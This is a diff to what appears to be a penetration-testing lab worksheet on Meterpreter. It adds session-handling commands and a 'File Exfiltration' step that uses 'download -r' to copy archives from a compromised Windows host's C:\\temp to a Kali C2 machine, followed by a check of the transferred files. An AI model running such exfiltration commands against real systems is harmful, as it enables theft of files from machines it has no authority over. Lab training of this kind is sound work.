@@ -30,8 +30,20 @@
 ### ⚡4. Start your new session on _Kali_⚡
    * `sessions -l`
    * `sessions -i 1`
+
 # 🌲Part B: File Exfiltration🌲
 **Read the Meterpreter documentation on exfiltration commands**
 ### ⚡1. Use the download command to transfer each archive from C:\temp\ to your c2 server⚡
-   * 
+   * `download -r C:\\temp\\archives /home/kali/Desktop/`
+
 ### ⚡2. Verify each file transferred completely to your c2⚡
+   * `ls -la ~/Desktop/`
+
+
+
+
+
+
+
+
+
